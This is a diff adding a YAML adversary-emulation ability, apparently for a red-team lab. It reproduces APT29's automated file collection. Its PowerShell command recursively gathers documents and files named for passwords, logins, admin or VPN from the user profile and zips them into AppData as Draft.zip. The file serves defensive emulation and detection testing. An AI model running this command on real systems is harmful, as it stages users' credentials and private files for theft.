@@ -1,0 +1,20 @@
+- requirements: []
+  name: APT29 S1 PowerShell collection via cmd - lab
+  description: Launch PowerShell from cmd and run APT29 Scenario 1 collection, creating
+    Draft.zip in AppData.
+  tactic: collection
+  technique_id: T1119
+  technique_name: Automated Collection
+  executors:
+  - cleanup: []
+    timeout: 180
+    platform: windows
+    name: cmd
+    payloads: []
+    parsers: []
+    command: powershell.exe -NoProfile -NonInteractive -Command "$env:APPDATA;$files=ChildItem
+      -Path $env:USERPROFILE\ -Include *.doc,*.xps,*.xls,*.ppt,*.pps,*.wps,*.wpd,*.ods,*.odt,*.lwp,*.jtd,*.pdf,*.zip,*.rar,*.docx,*.url,*.xlsx,*.pptx,*.ppsx,*.pst,*.ost,*psw*,*pass*,*login*,*admin*,*sifr*,*sifer*,*vpn,*.jpg,*.txt,*.lnk
+      -Recurse -ErrorAction SilentlyContinue | Select -ExpandProperty FullName; Compress-Archive
+      -LiteralPath $files -CompressionLevel Optimal -DestinationPath $env:APPDATA\Draft.Zip
+      -Force"
+  id: 451aa111-e0f2-4499-a6fb-3f0363fc4b42
